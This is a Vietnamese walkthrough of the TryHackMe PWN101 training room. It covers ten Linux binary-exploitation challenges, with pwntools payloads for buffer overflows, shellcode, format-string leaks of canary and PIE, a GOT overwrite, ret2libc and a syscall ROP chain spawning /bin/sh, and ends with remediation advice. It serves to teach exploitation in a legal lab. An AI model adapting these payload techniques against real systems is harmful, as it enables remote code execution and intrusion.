@@ -1,0 +1,185 @@
+---
+title: 'PWN101'
+description: 'Tour 10 chặng binary exploitation Linux: stack overflow, overwrite biến, ret2win, ret2shellcode, integer overflow, format-string leak, bypass canary+PIE, GOT overwrite, ret2libc, và một ROP chain thuần.'
+date: 2026-04-02
+platform: tryhackme
+room: 'PWN101'
+roomUrl: 'https://tryhackme.com/room/pwn101'
+difficulty: medium
+tags:
+  - 'reverse-engineering'
+  - 'rce'
+  - 'linux'
+vulnClasses: ['stack-based buffer overflow']
+translation: done
+draft: false
+---
+
+## **TryHackMe: PWN101 — Tour mười chặng khai thác binary Linux, từ stack smash đến ROP**
+
+_Một walkthrough cho phòng "PWN101" của TryHackMe: mười binary x86-64 độc lập trên các cổng 9001–9010 dạy khai thác binary Linux theo thứ tự — tràn một buffer, ghi đè một biến, return-to-win, tiêm shellcode, kích hoạt integer overflow, leak bằng format string, rồi vượt stack canary + PIE, hijack GOT, return-to-libc, và kết thúc bằng một ROP chain thuần. Mỗi binary pop một shell trên cổng của nó và thả ra một flag._
+
+> PWN101 là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên các binary luyện tập hợp pháp. Cả mười flag được che — các giá trị `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ tiến trình**
+
+<Callout type="tldr">
+
+Mười challenge, mỗi bài bật thêm một mitigation: **(1)** stack overflow sang một biến láng giềng → **(2)** ghi đè hai biến thành giá trị magic chính xác → **(3)** **ret2win** (không canary/PIE) → **(4)** **ret2shellcode** (NX tắt, leak địa chỉ stack) → **(5)** **integer overflow** (số có dấu tràn sang âm) → **(6)** **format-string leak** flag ngay trên stack → **(7)** format-string leak **canary + PIE base**, rồi BOF ret2win → **(8)** **GOT overwrite** bằng `%n` → **(9)** **ret2libc** (leak `puts`, tính libc base, gọi `system`) → **(10)** **ROP thuần** bằng syscall, không libc. Mỗi binary kết thúc bằng một shell và một flag.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Mười một cổng trả lời (22/ssh cộng 9001–9010). Với mỗi challenge bạn tải binary `pwnNNN`, cho thực thi được, và tấn công cổng tương ứng:
+
+```text
+chmod +x ./pwnNNN && checksec ./pwnNNN   # read the mitigations first
+# develop locally with pwntools' process(), then flip to remote($IP, 900N)
+```
+
+### **Điểm yếu: một lớp lỗi, mitigation được bật lại từng cái một**
+
+Mọi binary đều cùng một gốc rễ — một lời gọi tới primitive nhập liệu không an toàn (`gets`, `scanf("%s")`, hoặc `printf(user_input)`) tin vào độ dài hoặc format do kẻ tấn công kiểm soát. Thứ thay đổi là mitigation nào được bật khi biên dịch.
+
+<Callout type="insight">
+
+Toàn bộ thiết kế của PWN101 là `checksec` chính là tấm bản đồ. **Không canary + không PIE** → tràn thẳng tới một hàm win (ret2win). **NX tắt** → đặt shellcode lên stack và nhảy tới. **Canary bật** → phải _leak_ canary trước khi tràn qua nó. **PIE bật** → leak một con trỏ code để khôi phục base. **Full RELRO** → GOT chỉ đọc, nên chuyển sang return-to-libc. **Không được cho libc** → tự dựng syscall bằng ROP gadget. Đọc mitigation, và binary sẽ nói cho bạn kỹ thuật cần dùng.
+
+</Callout>
+
+### **Bước 1 — pwn101 (9001): tràn sang biến láng giềng**
+
+Một buffer nhập 60 byte nằm cạnh một biến kiểm tra. Tràn buffer làm lật biến đó và chương trình cho bạn một shell — không cần kiểm soát return address:
+
+```text
+payload = b"A" * (0x40 - 0x4 + 1)      # overflow the buffer into the adjacent var
+# remote($IP, 9001)  ->  cat flag.txt  ->  THM{<redacted>}
+```
+
+### **Bước 2 — pwn102 (9002): ghi đè hai biến thành giá trị magic**
+
+Nhánh win là `if (local_c==0xc0ff33 && local_10==0xc0d3) system("/bin/sh")`. Tràn 104 byte, rồi ghi cả hai giá trị (little-endian):
+
+```text
+payload = b"A"*104 + p32(0xc0d3) + p32(0xc0ff33)
+# THM{<redacted>}
+```
+
+### **Bước 3 — pwn103 (9003): return-to-win**
+
+`checksec`: không canary, không PIE. ret2win kinh điển — tràn tới saved RIP (offset 40), thêm một `ret` để căn stack, rồi return vào `admins_only()`:
+
+```text
+payload = b"A"*40 + p64(0x401377) + p64(0x401554)   # ret ; admins_only
+# THM{<redacted>}
+```
+
+### **Bước 4 — pwn104 (9004): return-to-shellcode**
+
+`checksec`: NX tắt (stack thực thi được). Chương trình thậm chí in một địa chỉ stack. Đặt một NOP sled cộng shellcode `execve("/bin/sh")` 27 byte ở đầu buffer, tràn RIP (offset 88), và nhảy vào sled:
+
+```text
+io.recvuntil(b"I'm waiting for you at "); leak = int(io.recvline(),16)
+payload = b"\x90"*16 + shellcode + b"A"*(88-16-len(shellcode)) + p64(leak+16)
+# THM{<redacted>}
+```
+
+### **Bước 5 — pwn105 (9005): integer overflow**
+
+Không có memory corruption nào cả — chỉ là số học có dấu. Hai int 32-bit dương có tổng vượt `0x7FFFFFFF` sẽ wrap thành số âm, và điều kiện `(int)result < 0` pop một shell:
+
+```text
+2147483647 + 1  ->  -2147483648   (0x80000000)
+# enter 2147483647 then 1  ->  THM{<redacted>}
+```
+
+### **Bước 6 — pwn106 (9006): format-string leak thông tin**
+
+Chương trình làm `printf(user_input)`. Vì flag đã nằm sẵn trên stack, một chuỗi `%p` in nó ra dưới dạng các qword little-endian rồi bạn ghép lại:
+
+```text
+payload = b"%6$p-%7$p-%8$p-%9$p-%10$p-%11$p"
+# unhex + reverse each qword  ->  THM{<redacted>}
+```
+
+### **Bước 7 — pwn107 (9007): vượt canary + PIE**
+
+`checksec`: canary và PIE đều bật, cộng một lỗi format-string. Dùng format string để leak hai thứ, rồi tràn:
+
+```text
+# leak: %13$p = canary (16 hex, ends in 00), %19$p = a code pointer (PIE base)
+io.sendline(b"%13$p-%19$p")
+pie_base = pie_leak - 0x992 ; get_streak = pie_base + 0x94c
+# overflow: 24 bytes, restore the real canary, 8 bytes saved RBP, return to get_streak
+payload = b"A"*24 + p64(canary) + b"B"*8 + p64(pie_base+0x6fe) + p64(get_streak)
+# THM{<redacted>}
+```
+
+### **Bước 8 — pwn108 (9008): GOT overwrite**
+
+PIE tắt và GOT ghi được, nên một format-string **ghi** (`%n`) có thể trỏ lại entry GOT của một hàm thư viện sang một hàm win. Ghi đè `puts@GOT` bằng `holidays()` (0x40123b); lần gọi `puts` tiếp theo chạy win:
+
+```text
+payload = fmtstr_payload(10, {elf.got['puts']: elf.symbols['holidays']})
+# THM{<redacted>}
+```
+
+### **Bước 9 — pwn109 (9009): return-to-libc**
+
+Không có hàm win, không PIE, nhưng cũng không có libc leak — vậy hãy leak một cái. Payload đầu: `pop rdi; ret` → `puts@plt(puts@got)` → return về `main`, in ra `puts` thật của libc. Xác định libc từ leak, rồi gọi `system("/bin/sh")`:
+
+```text
+# leak
+payload = b"A"*40 + p64(pop_rdi) + p64(elf.got['puts']) + p64(puts_plt) + p64(main)
+libc_base = leaked_puts - libc.sym['puts']
+# shell (note the extra ret for 16-byte alignment)
+payload = b"A"*40 + p64(ret) + p64(pop_rdi) + p64(binsh) + p64(system)
+# THM{<redacted>}
+```
+
+### **Bước 10 — pwn110 (9010): ROP thuần, không libc**
+
+Màn cuối không cho bạn libc, nên dựng `execve("/bin/sh", 0, 0)` hoàn toàn từ gadget trong binary: ghi `/bin/sh` vào `.bss`, zero `rsi`/`rdx`, đặt `rax=59`, và `syscall`:
+
+```text
+payload  = b"A"*40
+payload += p64(pop_rdi) + p64(bss) + p64(pop_rdx) + b"/bin/sh\x00" + p64(mov_rdi_rdx)
+payload += p64(pop_rsi) + p64(0) + p64(pop_rdx) + p64(0)
+payload += p64(pop_rax) + p64(59) + p64(syscall)
+# THM{<redacted>}
+```
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Mang tính giáo dục — nhưng mỗi chặng là một lớp RCE cấp production.** Các binary này cố ý dễ bị tấn công, nhưng mỗi bài minh họa một lỗi mà trong phần mềm thật tiếp cận được qua mạng chính là **thực thi mã từ xa** (lớp CVSS 9.8): stack và integer overflow, format-string đọc/ghi, GOT hijacking, và chiếm luồng điều khiển bằng ROP. Tiến trình này chính là cách một exploit hiện đại được dựng một khi một mitigation thiếu hoặc bị bypass.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Biên dịch với mọi mitigation:** `-fstack-protector-all` (canary), NX (mặc định), `-fPIE -pie` (ASLR cho code), và `-Wl,-z,relro,-z,now` (Full RELRO, GOT chỉ đọc). Mỗi cái riêng lẻ đã đánh bại một trong các challenge này.
+2. **Không bao giờ dùng hàm nhập liệu không an toàn.** Thay `gets` bằng `fgets` giới hạn độ dài, và `scanf("%s")` bằng một width specifier; không bao giờ đưa user input làm format string — luôn `printf("%s", input)`.
+3. **Validate số học integer** cho overflow có dấu (hoặc dùng checked/unsigned) trước khi dùng kết quả trong một quyết định bảo mật.
+4. **Giữ ASLR bật** toàn hệ thống; nó buộc kẻ tấn công phải leak trước khi ngắm.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Chạy** **`checksec`** **trước, luôn luôn.** Các mitigation đang bật quyết định kỹ thuật — lớp lỗi gần như không đổi qua cả mười bài.
+- **Leak là điều kiện tiên quyết, không phải phần thưởng.** Ngay khi canary hay PIE bật, bước một luôn là "leak nó" (thường qua lỗi format-string).
+- **Theo dấu GOT.** GOT ghi được + một hàm win = GOT overwrite; Full RELRO đóng cánh cửa đó và đẩy bạn sang ret2libc hoặc ROP thuần.
+- **Không phải "pwn" nào cũng là memory corruption.** pwn105 thắng chỉ bằng số học — đọc logic trước khi với tới một payload.
+
+Cảm ơn bạn đã đọc. PWN101 là cái thang sạch sẽ nhất đi xuyên qua khai thác userland Linux: cùng một lần đọc không an toàn, mười lần, với các lớp phòng thủ được bật lại từng cái cho đến khi bạn tự tay nặn một syscall ra từ các gadget.
